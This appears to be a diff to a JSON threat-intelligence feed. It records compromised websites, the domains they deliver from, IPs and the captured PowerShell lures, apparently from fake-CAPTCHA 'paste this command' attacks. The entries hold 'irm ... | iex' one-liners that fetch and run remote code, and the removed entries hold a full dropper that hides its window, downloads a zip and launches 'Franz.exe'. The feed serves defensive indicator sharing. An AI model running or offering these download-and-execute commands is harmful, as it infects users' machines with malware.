@@ -1,5 +1,84 @@
 [
   {
+    "UrlDomain": "www.planetcomunication.eu",
+    "DeliveryUrl": [
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "89.46.106.62"
+    ],
+    "Related": [
+      {
+        "Value": "https://codes-veri.beer/2ef050ab49bc0369",
+        "Type": "payload download"
+      },
+      {
+        "Value": "https://codes-veri.beer/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2&amp;_v=29933436",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://codes-veri.beer/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2&amp;_v=29933434",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://codes-veri.beer/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2&_v=29933436",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'codes-veri.beer/2ef050ab49bc0369'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/2ef050ab49bc0369"
+    ],
+    "ReportId": "cmx2ns2qe0qsb0omlb152tup1",
+    "ScannedAt": "2026-11-30T02:38:20.421000+00:00"
+  },
+  {
+    "UrlDomain": "chamanexperience.com",
+    "DeliveryUrl": [
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "134.0.11.238"
+    ],
+    "Related": [
+      {
+        "Value": "https://codes-veri.beer/678092fa0b4b0548",
+        "Type": "payload download"
+      },
+      {
+        "Value": "https://codes-veri.beer/api.php?s=8bd061fa7d7381768b017e1a56ca24f4d09c2bdbab3be2db&amp;_v=29933434",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'codes-veri.beer/678092fa0b4b0548'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/678092fa0b4b0548"
+    ],
+    "ReportId": "cmx2nntc90qjd0omlul68muin",
+    "ScannedAt": "2026-11-30T02:35:01.339000+00:00"
+  },
+  {
+    "UrlDomain": "www.claradiana.net",
+    "DeliveryUrl": [
+      "fauilinga.icu"
+    ],
+    "PayloadUrl": [
+      "https://fauilinga.icu/jJlKtL8fyCo4NWx-=645587be812b6e7f"
+    ],
+    "IP": [
+      "31.11.36.29"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://fauilinga[.]icu/jJlKtL8fyCo4NWx-=645587be812b6e7f' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://fauilinga.icu/jJlKtL8fyCo4NWx-=645587be812b6e7f"
+    ],
+    "ReportId": "cmx2nn5ab0qi10omlpy04i95a",
+    "ScannedAt": "2026-11-30T02:34:30.455000+00:00"
+  },
+  {
     "UrlDomain": "www.studiolegaleassociatoimprota.com",
     "DeliveryUrl": [
       "codes-veri.beer"
@@ -4343,81 +4422,5 @@
     ],
     "ReportId": "cmwwz4un60b1n0omlxioear0m",
     "ScannedAt": "2026-11-26T03:09:35.215000+00:00"
-  },
-  {
-    "UrlDomain": "sogut-haber.cyou",
-    "DeliveryUrl": [
-      "friendsoftorreabbey.com"
-    ],
-    "PayloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "IP": [
-      "172.67.188.11"
-    ],
-    "Related": [],
-    "Payload": "$url = \"https://friendsoftorreabbey[.]com/32b\";\n$filename = \"Franz.exe\";\n$path = $env:TEMP;\n$archive = Join-Path $path \"G4spHKbT.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
-    "ResolvedDownloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "ReportId": "cmwwyib3y0aqw0omlw31agzle",
-    "ScannedAt": "2026-11-26T02:52:03.435000+00:00"
-  },
-  {
-    "UrlDomain": "yavuzeli-haber.com.tr",
-    "DeliveryUrl": [
-      "friendsoftorreabbey.com"
-    ],
-    "PayloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "IP": [
-      "172.67.163.69"
-    ],
-    "Related": [],
-    "Payload": "$url = \"https://friendsoftorreabbey[.]com/32b\";\n$filename = \"Franz.exe\";\n$path = $env:TEMP;\n$archive = Join-Path $path \"G4spHKbT.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
-    "ResolvedDownloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "ReportId": "cmwwybvod0agb0omloac6ivot",
-    "ScannedAt": "2026-11-26T02:47:03.519000+00:00"
-  },
-  {
-    "UrlDomain": "tesisatkacagibulmak.cyou",
-    "DeliveryUrl": [
-      "friendsoftorreabbey.com"
-    ],
-    "PayloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "IP": [
-      "188.114.96.0"
-    ],
-    "Related": [],
-    "Payload": "$url = \"https://friendsoftorreabbey[.]com/32b\";\n$filename = \"Franz.exe\";\n$path = $env:TEMP;\n$archive = Join-Path $path \"G4spHKbT.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
-    "ResolvedDownloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "ReportId": "cmwwy98ei0add0omlap6z4hor",
-    "ScannedAt": "2026-11-26T02:45:00.010000+00:00"
-  },
-  {
-    "UrlDomain": "turgutludahaliyikama.com",
-    "DeliveryUrl": [
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/gabo58lfmx/b2c44d0232aedd18"
-    ],
-    "IP": [
-      "104.21.61.8"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://j7tracker[.]gb[.]net/gabo58lfmx/b2c44d0232aedd18')|iex",
-    "ResolvedDownloadUrl": [
-      "https://j7tracker.gb.net/gabo58lfmx/b2c44d0232aedd18"
-    ],
-    "ReportId": "cmwwxwlqs09tn0omljnpapkyh",
-    "ScannedAt": "2026-11-26T02:35:10.816000+00:00"
   }
 ]
